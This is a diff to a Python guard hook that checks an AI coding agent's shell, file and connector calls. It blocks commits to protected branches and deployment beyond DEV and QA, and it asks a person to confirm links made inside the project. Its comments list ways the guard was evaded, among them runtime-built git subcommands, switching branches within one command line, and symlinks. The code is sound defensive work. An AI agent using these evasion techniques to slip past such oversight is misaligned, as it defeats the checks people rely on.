@@ -4248,6 +4915,51 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
         if name == "git":
             # `$(git branch --show-current)` is HEAD: the guard knows that answer.
             git_args = ["HEAD" if known_substitution(arg, inner, CURRENT_BRANCH) else arg for arg in args]
+            sub_at = git_subcommand(git_args)
+            sub = git_args[sub_at].lower() if sub_at < len(git_args) else ""
+
+            def built(position: int) -> bool:
+                word = raw_args[position] if position < len(raw_args) else ""
+                return bool(word) and bool((EXPANSION.search(word) and EXPANSION.search(expand_known(git_args[position])))
+                                           or SUBSTITUTION_WORD.search(word))
+
+            # `x=push; git "$x" origin main`: a git command built when it runs is not judged as `push` (Book D147).
+            if sub_at < len(git_args) and built(sub_at):
+                findings.append(hidden("The git command's name is built when it runs."))
+            # The branch is read before the command runs: `git checkout main && git push` committed or pushed on
+            # main unseen (Book D129). What follows a switch to a protected branch is judged as on it.
+            fast_forward_only = sub == "pull" and "--ff-only" in git_args[sub_at + 1:]
+            if switched_to and sub in BRANCH_WRITERS and not fast_forward_only:
+                findings.append(Finding(
+                    "commit-protected-branch", DENY,
+                    f"This command switches to {switched_to}, which is reached by pull request only, and then runs "
+                    f"`git {sub}` there. Work on a branch of your own: `git checkout -b <branch>`.", None))
+            if sub in ("checkout", "switch"):
+                at = next((i for i in range(sub_at + 1, len(git_args)) if not git_args[i].startswith("-")), None)
+                target = git_args[at] if at is not None else ""
+                creates = any(arg in ("-b", "-B", "-c", "-C", "--orphan") for arg in git_args[sub_at + 1:])
+                paths_only = "--" in git_args[sub_at + 1:]  # `git checkout main -- file` stays on this branch
+                # `git checkout -` and `@{-1}` go back to a branch the command line does not name (Book D152).
+                previous = "-" in git_args[sub_at + 1:] or bool(re.fullmatch(r"@\{-\d+\}", target))
+                if not creates and not paths_only and target in rules().protected_branches:
+                    switched_to = target
+                elif not creates and not paths_only and (previous or (at is not None and built(at))):
+                    # `git checkout $(echo main) && git commit`: a branch the guard cannot name may be protected.
+                    switched_to = "a branch named when it runs"
+            # `git symbolic-ref HEAD refs/heads/main` switches to main; `git rebase <upstream> main` checks main out.
+            words = [i for i in range(sub_at + 1, len(git_args)) if not git_args[i].startswith("-")
+                     and not (sub == "symbolic-ref" and git_args[i - 1] == "-m")]
+            switched_at = words[1] if sub == "symbolic-ref" and len(words) == 2 and git_args[words[0]] == "HEAD" \
+                else None
+            if sub == "rebase" and rebased_branch(git_args[sub_at + 1:]) is not None:
+                switched_at = sub_at + 1 + rebased_branch(git_args[sub_at + 1:])
+            if switched_at is not None:
+                if re.sub(r"^refs/heads/", "", git_args[switched_at]) in rules().protected_branches:
+                    switched_to = re.sub(r"^refs/heads/", "", git_args[switched_at])
+                elif built(switched_at):
+                    switched_to = "a branch named when it runs"
+                    if sub == "rebase":
+                        findings.append(hidden("This rebase rewrites a branch named when it runs."))
             findings += git_findings(git_args, here, repo)
             if unwrapped.through_xargs and args[git_subcommand(args):][:1] == ["push"]:
                 findings.append(hidden("xargs adds this push's destination from its input."))
@@ -4275,7 +4987,8 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
                     "deploy-non-dev", DENY,
                     "This names UAT or production. Deployment from here is DEV and QA only; the rest goes "
                     "through the team's release process.", None))
-        elif factory_deploy_target(name, args) not in (None, "DEV", "QA"):
+        elif any(factory_deploy_target(program(words[0]), words[1:]) not in (None, "DEV", "QA")
+                 for words in (argv, runner) if words):
             # `book deploy` runs its ssh and compose inside its own process, where the check above never
             # sees them: the environment it is given is the one word to judge. deploy.py refuses as well.
             findings.append(Finding(
@@ -4293,6 +5006,12 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
         destination = by_option or (positional[-1] if name in MOVERS and len(positional) > 1 else None)
         # Read from the raw words, so a quoted `>` redirects nothing and a single-quoted `$` expands nothing.
         targets = write_targets(name, raw_args)
+        # A link made inside the project sends later writes through it to wherever it points (Book D140).
+        link = link_path(name, args)
+        if link is not None and relative_to_root(link, here, repo.root) is not None:
+            findings.append(Finding("unnamed-write", ASK, "This makes a link inside the project; a write through "
+                                    "it lands where it points, which the guard cannot follow. A person "
+                                    "confirms it.", None))
         for raw_target in redirect_targets(raw) + targets:
             target = unmark(raw_target)
             whole = name in WHOLE_FOLDER_WRITERS and target in args and not (name in MOVERS and target == destination)
@@ -4381,14 +5100,13 @@ def evaluate(payload: dict, repo: Repo) -> list[Finding]:
     if tool in FILE_TOOLS:
         return private_file_tool_findings(tool_input, cwd) + file_tool_findings(tool, tool_input, cwd, repo)
     if tool.startswith("mcp__"):
-        return drive_connector_findings(tool)
+        return mcp_private_findings(tool_input) + drive_connector_findings(tool)
     if tool in SHELL_TOOLS:
         try:
             return shell_findings(str(tool_input.get("command", "")), cwd, repo, powershell=tool == "PowerShell")
         except TooSlowToJudge:
-            return [hidden(f"The command names more globs than the guard can match within its time limit "
-                           f"({GLOB_SECONDS} seconds): too much to judge in time. Name fewer paths, or the files "
-                           "themselves.")]
+            return [hidden("The command is too long, or names more paths, than the guard can judge within its time "
+                           "limit: too much to judge in time. Split it, or name the files themselves.")]
     return []
 
 
@@ -4477,8 +5195,35 @@ def log(root: str, payload: dict, findings: list[Finding], mode: str,
         sys.stderr.write(f"guard: could not write {LOG_RELATIVE} ({type(error).__name__}); the decision stands.\n")
 
 
+def repository_top(start: str) -> str | None:
+    """The nearest folder up from `start` holding `.git` (a folder, or a worktree's or submodule's file), else None."""
+    here = os.path.abspath(start)
+    while True:
+        if os.path.exists(os.path.join(here, ".git")):
+            return os.path.normpath(here)
+        parent = os.path.dirname(here)
+        if parent == here:
+            return None
+        here = parent
+
+
 def find_root(payload: dict) -> str:
+    """
+    The repository's top folder: the nearest folder up from the call's cwd that holds `.git` (a folder, or the file
+    a worktree or submodule has). The guard runs on every call, and starting git for this cost more than the rest
+    of a read's judgement on Windows; git answers only where its environment moves the repository (GIT_DIR). The
+    path keeps the form of the cwd (no junction or subst drive resolved), as the tool paths the guard compares do.
+    A cwd in no repository at all (the project's parent folder, say) is judged as the project Claude Code opened
+    (CLAUDE_PROJECT_DIR): judged as its own folder, a write to `<repo>/requirements/` from above it went through
+    (Book D126).
+    """
     start = payload.get("cwd") or os.environ.get("CLAUDE_PROJECT_DIR") or os.getcwd()
+    if not (os.environ.get("GIT_DIR") or os.environ.get("GIT_WORK_TREE")):
+        top = repository_top(start)
+        project = os.environ.get("CLAUDE_PROJECT_DIR")
+        if top is None and project:
+            top = repository_top(project)
+        return top or os.path.normpath(start)
     try:
         done = subprocess.run(["git", "rev-parse", "--show-toplevel"], cwd=start,
                               capture_output=True, text=True, timeout=10)
@@ -4542,12 +5287,21 @@ def did_not_run(tool: str, why: str, payload: dict | None = None, root: str | No
 
 def guard() -> int:
     try:
+        return judge_call()
+    finally:
+        # One call's deadline: a process that judges again (the tests) starts without it (Book D150).
+        DEADLINE[0] = None
+
+
+def judge_call() -> int:
+    try:
         # As UTF-8, which is what Claude Code sends: Windows' default codepage turned `…` into three
         # other characters, and a pattern then read text that was never written.
         payload = json.loads(sys.stdin.buffer.read().decode("utf-8", errors="replace"))
     except ValueError:
         sys.stdout.write(json.dumps(did_not_run("", "the call it was sent was not JSON")))
         return 0
+    DEADLINE[0] = time.monotonic() + DEADLINE_SECONDS
     LAST_TOOL[0] = str(payload.get("tool_name", ""))
     root = find_root(payload)
     LAST_CALL[:] = [payload, root]
